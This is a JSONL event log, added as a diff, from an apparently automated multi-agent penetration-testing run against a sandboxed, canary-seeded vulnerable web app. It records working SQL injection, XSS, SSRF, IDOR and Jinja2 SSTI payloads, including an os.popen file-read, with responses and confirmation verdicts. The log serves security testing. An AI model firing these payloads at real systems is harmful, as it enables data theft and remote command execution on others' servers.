@@ -1,0 +1,105 @@
+{"seq":1,"time":"2026-12-12T15:30:00Z","kind":"stage_started","stage":"sandbox"}
+{"seq":2,"time":"2026-12-12T15:30:38.412Z","kind":"stage_ended","stage":"sandbox","status":"complete"}
+{"seq":3,"time":"2026-12-12T15:30:38.417Z","kind":"stage_started","stage":"recon"}
+{"seq":4,"time":"2026-12-12T15:30:55.287Z","kind":"stage_ended","stage":"recon","status":"complete"}
+{"seq":5,"time":"2026-12-12T15:30:55.291Z","kind":"stage_started","stage":"oracle"}
+{"seq":6,"time":"2026-12-12T15:30:58.413Z","kind":"stage_ended","stage":"oracle","status":"complete"}
+{"seq":7,"time":"2026-12-12T15:30:58.419Z","kind":"stage_started","stage":"attack"}
+{"seq":8,"time":"2026-12-12T15:30:58.439Z","kind":"invoke_agent","stage":"attack","agent":"planner"}
+{"seq":9,"time":"2026-12-12T15:31:05.279Z","kind":"budget_tick","stage":"attack","agent":"planner","usage":{"prompt_tokens":11482,"output_tokens":412,"llm_calls":1,"usd":0.002544,"budget_usd":2}}
+{"seq":10,"time":"2026-12-12T15:31:05.279Z","kind":"execute_tool","stage":"attack","agent":"planner","tool":"search_code","detail":"pattern: execute\\(|render_template_string|requests\\.get"}
+{"seq":11,"time":"2026-12-12T15:31:05.32Z","kind":"tool_returned","stage":"attack","agent":"planner","tool":"search_code","detail":"app/app.py:108 cur.execute(\"SELECT name FROM items WHERE id = \" + item_id)\napp/app.py:199 resp = requests.get(url, timeout=3)\napp/app.py:258 return render_template_string(\"<p>Hello \" + name + \"</p>\")"}
+{"seq":12,"time":"2026-12-12T15:31:10.53Z","kind":"budget_tick","stage":"attack","agent":"planner","usage":{"prompt_tokens":24442,"output_tokens":1100,"llm_calls":2,"usd":0.005548,"budget_usd":2}}
+{"seq":13,"time":"2026-12-12T15:31:10.53Z","kind":"execute_tool","stage":"attack","agent":"planner","tool":"submit_plan"}
+{"seq":14,"time":"2026-12-12T15:31:10.533Z","kind":"tool_returned","stage":"attack","agent":"planner","tool":"submit_plan","detail":"5 work items: injection, xss, ssrf, authz, ssti"}
+{"seq":15,"time":"2026-12-12T15:31:10.545Z","kind":"invoke_agent","stage":"attack","agent":"exploit-injection-0"}
+{"seq":16,"time":"2026-12-12T15:31:14.955Z","kind":"budget_tick","stage":"attack","agent":"exploit-injection-0","usage":{"prompt_tokens":30656,"output_tokens":1333,"llm_calls":3,"usd":0.006931,"budget_usd":2}}
+{"seq":17,"time":"2026-12-12T15:31:14.955Z","kind":"execute_tool","stage":"attack","agent":"exploit-injection-0","tool":"read_code","detail":"app/app.py lines 100-126"}
+{"seq":18,"time":"2026-12-12T15:31:14.964Z","kind":"tool_returned","stage":"attack","agent":"exploit-injection-0","tool":"read_code","detail":"@app.route(\"/items\")\ndef items():\n    # VULNERABLE: the id is concatenated straight into the SQL text, so\n    item_id = request.args.get(\"id\", \"1\")"}
+{"seq":19,"time":"2026-12-12T15:31:18.944Z","kind":"budget_tick","stage":"attack","agent":"exploit-injection-0","usage":{"prompt_tokens":37758,"output_tokens":1523,"llm_calls":4,"usd":0.008465,"budget_usd":2}}
+{"seq":20,"time":"2026-12-12T15:31:18.944Z","kind":"execute_tool","stage":"attack","agent":"exploit-injection-0","tool":"http_request","method":"GET","route":"/items?id=1"}
+{"seq":21,"time":"2026-12-12T15:31:18.981Z","kind":"tool_returned","stage":"attack","agent":"exploit-injection-0","tool":"http_request","method":"GET","route":"/items?id=1","http_status":200,"detail":"widget"}
+{"seq":22,"time":"2026-12-12T15:31:23.611Z","kind":"budget_tick","stage":"attack","agent":"exploit-injection-0","usage":{"prompt_tokens":45146,"output_tokens":1764,"llm_calls":5,"usd":0.010088,"budget_usd":2}}
+{"seq":23,"time":"2026-12-12T15:31:23.611Z","kind":"execute_tool","stage":"attack","agent":"exploit-injection-0","tool":"http_request","method":"GET","route":"/items?id=0%20UNION%20SELECT%20value%20FROM%20secrets--"}
+{"seq":24,"time":"2026-12-12T15:31:23.655Z","kind":"tool_returned","stage":"attack","agent":"exploit-injection-0","tool":"http_request","method":"GET","route":"/items?id=0%20UNION%20SELECT%20value%20FROM%20secrets--","http_status":200,"detail":"zt-canary-4f1c9e0b7a2d"}
+{"seq":25,"time":"2026-12-12T15:31:27.525Z","kind":"budget_tick","stage":"attack","agent":"exploit-injection-0","usage":{"prompt_tokens":52847,"output_tokens":2082,"llm_calls":6,"usd":0.011819,"budget_usd":2}}
+{"seq":26,"time":"2026-12-12T15:31:27.525Z","kind":"execute_tool","stage":"attack","agent":"exploit-injection-0","tool":"submit_finding"}
+{"seq":27,"time":"2026-12-12T15:31:27.525Z","kind":"candidate_submitted","stage":"attack","agent":"exploit-injection-0","method":"GET","route":"/items?id=0%20UNION%20SELECT%20value%20FROM%20secrets--","candidate_id":"20261212-153000-a1b2-001","class":"injection","title":"UNION-based SQL injection in GET /items id parameter"}
+{"seq":28,"time":"2026-12-12T15:31:27.525Z","kind":"tool_returned","stage":"attack","agent":"exploit-injection-0","tool":"submit_finding","detail":"recorded as 20261212-153000-a1b2-001"}
+{"seq":29,"time":"2026-12-12T15:31:31.645Z","kind":"budget_tick","stage":"attack","agent":"exploit-injection-0","usage":{"prompt_tokens":60797,"output_tokens":2287,"llm_calls":7,"usd":0.013532,"budget_usd":2}}
+{"seq":30,"time":"2026-12-12T15:31:31.645Z","kind":"execute_tool","stage":"attack","agent":"exploit-injection-0","tool":"http_request","method":"GET","route":"/search?id=0%20UNION%20SELECT%20value%20FROM%20secrets--"}
+{"seq":31,"time":"2026-12-12T15:31:31.68Z","kind":"tool_returned","stage":"attack","agent":"exploit-injection-0","tool":"http_request","method":"GET","route":"/search?id=0%20UNION%20SELECT%20value%20FROM%20secrets--","http_status":200,"detail":"no item"}
+{"seq":32,"time":"2026-12-12T15:31:35.23Z","kind":"budget_tick","stage":"attack","agent":"exploit-injection-0","usage":{"prompt_tokens":68987,"output_tokens":2584,"llm_calls":8,"usd":0.015348,"budget_usd":2}}
+{"seq":33,"time":"2026-12-12T15:31:35.23Z","kind":"execute_tool","stage":"attack","agent":"exploit-injection-0","tool":"submit_finding"}
+{"seq":34,"time":"2026-12-12T15:31:35.23Z","kind":"candidate_submitted","stage":"attack","agent":"exploit-injection-0","method":"GET","route":"/search?id=0%20UNION%20SELECT%20value%20FROM%20secrets--","candidate_id":"20261212-153000-a1b2-002","class":"injection","title":"Possible SQL injection in GET /search id parameter"}
+{"seq":35,"time":"2026-12-12T15:31:35.23Z","kind":"tool_returned","stage":"attack","agent":"exploit-injection-0","tool":"submit_finding","detail":"recorded as 20261212-153000-a1b2-002"}
+{"seq":36,"time":"2026-12-12T15:31:35.245Z","kind":"invoke_agent","stage":"attack","agent":"exploit-xss-1"}
+{"seq":37,"time":"2026-12-12T15:31:39.525Z","kind":"budget_tick","stage":"attack","agent":"exploit-xss-1","usage":{"prompt_tokens":75117,"output_tokens":2844,"llm_calls":9,"usd":0.01673,"budget_usd":2}}
+{"seq":38,"time":"2026-12-12T15:31:39.525Z","kind":"execute_tool","stage":"attack","agent":"exploit-xss-1","tool":"http_request","method":"GET","route":"/reflect?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E"}
+{"seq":39,"time":"2026-12-12T15:31:39.556Z","kind":"tool_returned","stage":"attack","agent":"exploit-xss-1","tool":"http_request","method":"GET","route":"/reflect?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E","http_status":200,"detail":"<p>You searched for: <script>alert(1)</script></p>"}
+{"seq":40,"time":"2026-12-12T15:31:43.276Z","kind":"budget_tick","stage":"attack","agent":"exploit-xss-1","usage":{"prompt_tokens":81719,"output_tokens":3058,"llm_calls":10,"usd":0.018179,"budget_usd":2}}
+{"seq":41,"time":"2026-12-12T15:31:43.276Z","kind":"execute_tool","stage":"attack","agent":"exploit-xss-1","tool":"xss_check","detail":"GET /reflect?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E"}
+{"seq":42,"time":"2026-12-12T15:31:45.116Z","kind":"tool_returned","stage":"attack","agent":"exploit-xss-1","tool":"xss_check","detail":"script executed in the attacker browser"}
+{"seq":43,"time":"2026-12-12T15:31:48.126Z","kind":"budget_tick","stage":"attack","agent":"exploit-xss-1","usage":{"prompt_tokens":88707,"output_tokens":3334,"llm_calls":11,"usd":0.019742,"budget_usd":2}}
+{"seq":44,"time":"2026-12-12T15:31:48.126Z","kind":"execute_tool","stage":"attack","agent":"exploit-xss-1","tool":"submit_finding"}
+{"seq":45,"time":"2026-12-12T15:31:48.126Z","kind":"candidate_submitted","stage":"attack","agent":"exploit-xss-1","method":"GET","route":"/reflect?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E","candidate_id":"20261212-153000-a1b2-003","class":"xss","title":"Reflected XSS in GET /reflect q parameter"}
+{"seq":46,"time":"2026-12-12T15:31:48.126Z","kind":"tool_returned","stage":"attack","agent":"exploit-xss-1","tool":"submit_finding","detail":"recorded as 20261212-153000-a1b2-003"}
+{"seq":47,"time":"2026-12-12T15:31:52.526Z","kind":"budget_tick","stage":"attack","agent":"exploit-xss-1","usage":{"prompt_tokens":96017,"output_tokens":3635,"llm_calls":12,"usd":0.021384,"budget_usd":2}}
+{"seq":48,"time":"2026-12-12T15:31:52.526Z","kind":"execute_tool","stage":"attack","agent":"exploit-xss-1","tool":"http_request","method":"POST","route":"/submit"}
+{"seq":49,"time":"2026-12-12T15:31:52.578Z","kind":"tool_returned","stage":"attack","agent":"exploit-xss-1","tool":"http_request","method":"POST","route":"/submit","http_status":302,"detail":"<a href=\"/inbox\">/inbox</a>"}
+{"seq":50,"time":"2026-12-12T15:31:56.478Z","kind":"budget_tick","stage":"attack","agent":"exploit-xss-1","usage":{"prompt_tokens":103737,"output_tokens":3923,"llm_calls":13,"usd":0.023101,"budget_usd":2}}
+{"seq":51,"time":"2026-12-12T15:31:56.478Z","kind":"execute_tool","stage":"attack","agent":"exploit-xss-1","tool":"submit_finding"}
+{"seq":52,"time":"2026-12-12T15:31:56.478Z","kind":"candidate_submitted","stage":"attack","agent":"exploit-xss-1","method":"POST","route":"/submit","candidate_id":"20261212-153000-a1b2-004","class":"xss","title":"Stored XSS: /submit message rendered unescaped on /inbox"}
+{"seq":53,"time":"2026-12-12T15:31:56.478Z","kind":"tool_returned","stage":"attack","agent":"exploit-xss-1","tool":"submit_finding","detail":"recorded as 20261212-153000-a1b2-004"}
+{"seq":54,"time":"2026-12-12T15:31:56.492Z","kind":"invoke_agent","stage":"attack","agent":"exploit-ssrf-2"}
+{"seq":55,"time":"2026-12-12T15:32:00.482Z","kind":"budget_tick","stage":"attack","agent":"exploit-ssrf-2","usage":{"prompt_tokens":109812,"output_tokens":4121,"llm_calls":14,"usd":0.024435,"budget_usd":2}}
+{"seq":56,"time":"2026-12-12T15:32:00.482Z","kind":"execute_tool","stage":"attack","agent":"exploit-ssrf-2","tool":"oob_token"}
+{"seq":57,"time":"2026-12-12T15:32:00.486Z","kind":"tool_returned","stage":"attack","agent":"exploit-ssrf-2","tool":"oob_token","detail":"token t-8c41d2 issued; callback URL http://zt-oob:8080/t-8c41d2"}
+{"seq":58,"time":"2026-12-12T15:32:03.796Z","kind":"budget_tick","stage":"attack","agent":"exploit-ssrf-2","usage":{"prompt_tokens":116232,"output_tokens":4297,"llm_calls":15,"usd":0.025825,"budget_usd":2}}
+{"seq":59,"time":"2026-12-12T15:32:03.796Z","kind":"execute_tool","stage":"attack","agent":"exploit-ssrf-2","tool":"http_request","method":"GET","route":"/fetch?url=http%3A%2F%2Fzt-oob%3A8080%2Ft-8c41d2"}
+{"seq":60,"time":"2026-12-12T15:32:03.914Z","kind":"tool_returned","stage":"attack","agent":"exploit-ssrf-2","tool":"http_request","method":"GET","route":"/fetch?url=http%3A%2F%2Fzt-oob%3A8080%2Ft-8c41d2","http_status":200,"detail":"ok"}
+{"seq":61,"time":"2026-12-12T15:32:03.914Z","kind":"execute_tool","stage":"attack","agent":"exploit-ssrf-2","tool":"oob_poll","detail":"t-8c41d2"}
+{"seq":62,"time":"2026-12-12T15:32:04.421Z","kind":"tool_returned","stage":"attack","agent":"exploit-ssrf-2","tool":"oob_poll","detail":"1 callback: GET /t-8c41d2 from 10.89.2.4"}
+{"seq":63,"time":"2026-12-12T15:32:07.881Z","kind":"budget_tick","stage":"attack","agent":"exploit-ssrf-2","usage":{"prompt_tokens":123083,"output_tokens":4551,"llm_calls":16,"usd":0.027347,"budget_usd":2}}
+{"seq":64,"time":"2026-12-12T15:32:07.881Z","kind":"execute_tool","stage":"attack","agent":"exploit-ssrf-2","tool":"submit_finding"}
+{"seq":65,"time":"2026-12-12T15:32:07.881Z","kind":"candidate_submitted","stage":"attack","agent":"exploit-ssrf-2","method":"GET","route":"/fetch?url=http%3A%2F%2Fzt-oob%3A8080%2Ft-8c41d2","candidate_id":"20261212-153000-a1b2-005","class":"ssrf","title":"Server-side request forgery in GET /fetch url parameter"}
+{"seq":66,"time":"2026-12-12T15:32:07.881Z","kind":"tool_returned","stage":"attack","agent":"exploit-ssrf-2","tool":"submit_finding","detail":"recorded as 20261212-153000-a1b2-005"}
+{"seq":67,"time":"2026-12-12T15:32:07.894Z","kind":"invoke_agent","stage":"attack","agent":"exploit-authz-3"}
+{"seq":68,"time":"2026-12-12T15:32:11.944Z","kind":"budget_tick","stage":"attack","agent":"exploit-authz-3","usage":{"prompt_tokens":129063,"output_tokens":4756,"llm_calls":17,"usd":0.028666,"budget_usd":2}}
+{"seq":69,"time":"2026-12-12T15:32:11.944Z","kind":"execute_tool","stage":"attack","agent":"exploit-authz-3","tool":"http_request","method":"GET","route":"/api/notes/1"}
+{"seq":70,"time":"2026-12-12T15:32:11.973Z","kind":"tool_returned","stage":"attack","agent":"exploit-authz-3","tool":"http_request","method":"GET","route":"/api/notes/1","http_status":200,"detail":"{\"id\": 1, \"owner\": \"admin\", \"body\": \"zt-canary-91d07e55c3ab\"}"}
+{"seq":71,"time":"2026-12-12T15:32:15.093Z","kind":"budget_tick","stage":"attack","agent":"exploit-authz-3","usage":{"prompt_tokens":135440,"output_tokens":4944,"llm_calls":18,"usd":0.030054,"budget_usd":2}}
+{"seq":72,"time":"2026-12-12T15:32:15.093Z","kind":"execute_tool","stage":"attack","agent":"exploit-authz-3","tool":"http_request","method":"GET","route":"/api/mynotes/1"}
+{"seq":73,"time":"2026-12-12T15:32:15.12Z","kind":"tool_returned","stage":"attack","agent":"exploit-authz-3","tool":"http_request","method":"GET","route":"/api/mynotes/1","http_status":401,"detail":"{\"error\": \"login required\"}"}
+{"seq":74,"time":"2026-12-12T15:32:18.7Z","kind":"budget_tick","stage":"attack","agent":"exploit-authz-3","usage":{"prompt_tokens":142144,"output_tokens":5210,"llm_calls":19,"usd":0.031555,"budget_usd":2}}
+{"seq":75,"time":"2026-12-12T15:32:18.7Z","kind":"execute_tool","stage":"attack","agent":"exploit-authz-3","tool":"submit_finding"}
+{"seq":76,"time":"2026-12-12T15:32:18.7Z","kind":"candidate_submitted","stage":"attack","agent":"exploit-authz-3","method":"GET","route":"/api/notes/1","candidate_id":"20261212-153000-a1b2-006","class":"authz","title":"IDOR: GET /api/notes/<id> returns any user's note without an ownership check"}
+{"seq":77,"time":"2026-12-12T15:32:18.7Z","kind":"tool_returned","stage":"attack","agent":"exploit-authz-3","tool":"submit_finding","detail":"recorded as 20261212-153000-a1b2-006"}
+{"seq":78,"time":"2026-12-12T15:32:18.712Z","kind":"invoke_agent","stage":"attack","agent":"exploit-ssti-4"}
+{"seq":79,"time":"2026-12-12T15:32:22.582Z","kind":"budget_tick","stage":"attack","agent":"exploit-ssti-4","usage":{"prompt_tokens":148194,"output_tokens":5424,"llm_calls":20,"usd":0.032893,"budget_usd":2}}
+{"seq":80,"time":"2026-12-12T15:32:22.582Z","kind":"execute_tool","stage":"attack","agent":"exploit-ssti-4","tool":"http_request","method":"GET","route":"/hello?name=%7B%7B7*7%7D%7D"}
+{"seq":81,"time":"2026-12-12T15:32:22.612Z","kind":"tool_returned","stage":"attack","agent":"exploit-ssti-4","tool":"http_request","method":"GET","route":"/hello?name=%7B%7B7*7%7D%7D","http_status":200,"detail":"<p>Hello {{7*7}}</p>"}
+{"seq":82,"time":"2026-12-12T15:32:22.612Z","kind":"execute_tool","stage":"attack","agent":"exploit-ssti-4","tool":"http_request","method":"GET","route":"/render?name=%7B%7B7*7%7D%7D"}
+{"seq":83,"time":"2026-12-12T15:32:22.645Z","kind":"tool_returned","stage":"attack","agent":"exploit-ssti-4","tool":"http_request","method":"GET","route":"/render?name=%7B%7B7*7%7D%7D","http_status":200,"detail":"<p>Hello 49</p>"}
+{"seq":84,"time":"2026-12-12T15:32:26.285Z","kind":"budget_tick","stage":"attack","agent":"exploit-ssti-4","usage":{"prompt_tokens":154727,"output_tokens":5671,"llm_calls":21,"usd":0.034348,"budget_usd":2}}
+{"seq":85,"time":"2026-12-12T15:32:26.285Z","kind":"execute_tool","stage":"attack","agent":"exploit-ssti-4","tool":"http_request","method":"GET","route":"/render?name=%7B%7Bcycler.__init__.__globals__.os.popen(%27cat%20%2Ftmp%2Fzt_ssti_flag.txt%27).read()%7D%7D"}
+{"seq":86,"time":"2026-12-12T15:32:26.326Z","kind":"tool_returned","stage":"attack","agent":"exploit-ssti-4","tool":"http_request","method":"GET","route":"/render?name=%7B%7Bcycler.__init__.__globals__.os.popen(%27cat%20%2Ftmp%2Fzt_ssti_flag.txt%27).read()%7D%7D","http_status":200,"detail":"<p>Hello zt-canary-e27a6b13f940</p>"}
+{"seq":87,"time":"2026-12-12T15:32:29.626Z","kind":"budget_tick","stage":"attack","agent":"exploit-ssti-4","usage":{"prompt_tokens":161639,"output_tokens":5973,"llm_calls":22,"usd":0.035912,"budget_usd":2}}
+{"seq":88,"time":"2026-12-12T15:32:29.626Z","kind":"execute_tool","stage":"attack","agent":"exploit-ssti-4","tool":"submit_finding"}
+{"seq":89,"time":"2026-12-12T15:32:29.626Z","kind":"candidate_submitted","stage":"attack","agent":"exploit-ssti-4","method":"GET","route":"/render?name=%7B%7Bcycler.__init__.__globals__.os.popen(%27cat%20%2Ftmp%2Fzt_ssti_flag.txt%27).read()%7D%7D","candidate_id":"20261212-153000-a1b2-007","class":"ssti","title":"Jinja2 SSTI in GET /render name parameter reads files"}
+{"seq":90,"time":"2026-12-12T15:32:29.626Z","kind":"tool_returned","stage":"attack","agent":"exploit-ssti-4","tool":"submit_finding","detail":"recorded as 20261212-153000-a1b2-007"}
+{"seq":91,"time":"2026-12-12T15:32:31.836Z","kind":"stage_ended","stage":"attack","status":"complete"}
+{"seq":92,"time":"2026-12-12T15:32:31.844Z","kind":"stage_started","stage":"confirm"}
+{"seq":93,"time":"2026-12-12T15:32:36.704Z","kind":"warning","stage":"confirm","detail":"OOB oracle disabled: sandbox: OOB sink down: zt-oob exited (code 137) when the attacker was stopped"}
+{"seq":94,"time":"2026-12-12T15:32:42.914Z","kind":"oracle_verdict","stage":"confirm","candidate_id":"20261212-153000-a1b2-001","class":"injection","oracle":"canary","verdict":"confirmed","detail":"canary of the secrets row appeared in the replayed response"}
+{"seq":95,"time":"2026-12-12T15:32:48.754Z","kind":"oracle_verdict","stage":"confirm","candidate_id":"20261212-153000-a1b2-002","class":"injection","oracle":"canary","verdict":"unconfirmed","detail":"replayed PoC: no canary in the response (HTTP 200, 7 bytes)"}
+{"seq":96,"time":"2026-12-12T15:32:57.874Z","kind":"oracle_verdict","stage":"confirm","candidate_id":"20261212-153000-a1b2-003","class":"xss","oracle":"browser","verdict":"confirmed","detail":"victim Chrome ran injected script; per-visit zt_canary cookie read"}
+{"seq":97,"time":"2026-12-12T15:33:12.304Z","kind":"oracle_verdict","stage":"confirm","candidate_id":"20261212-153000-a1b2-004","class":"xss","oracle":"browser","verdict":"error","detail":"victim session check GET /inbox answered 500 after reset; stored XSS could not be checked"}
+{"seq":98,"time":"2026-12-12T15:33:12.307Z","kind":"oracle_verdict","stage":"confirm","candidate_id":"20261212-153000-a1b2-005","class":"ssrf","oracle":"oob","verdict":"not_evaluated","detail":"the OOB sink went down when the attacker was stopped"}
+{"seq":99,"time":"2026-12-12T15:33:17.817Z","kind":"oracle_verdict","stage":"confirm","candidate_id":"20261212-153000-a1b2-006","class":"authz","oracle":"canary","verdict":"confirmed","detail":"canary of the admin note appeared in the replayed response"}
+{"seq":100,"time":"2026-12-12T15:33:23.837Z","kind":"oracle_verdict","stage":"confirm","candidate_id":"20261212-153000-a1b2-007","class":"ssti","oracle":"canary","verdict":"confirmed","detail":"canary of the flag file appeared in the replayed response"}
+{"seq":101,"time":"2026-12-12T15:33:23.851Z","kind":"stage_ended","stage":"confirm","status":"partial","detail":"OOB oracle disabled: sandbox: OOB sink down: zt-oob exited (code 137) when the attacker was stopped; 1 candidate(s) could not be confirmed (error)"}
+{"seq":102,"time":"2026-12-12T15:33:23.857Z","kind":"stage_started","stage":"teardown"}
+{"seq":103,"time":"2026-12-12T15:33:31.199Z","kind":"stage_ended","stage":"teardown","status":"complete"}
+{"seq":104,"time":"2026-12-12T15:33:31.202Z","kind":"stage_started","stage":"report"}
+{"seq":105,"time":"2026-12-12T15:33:31.39Z","kind":"stage_ended","stage":"report","status":"complete"}
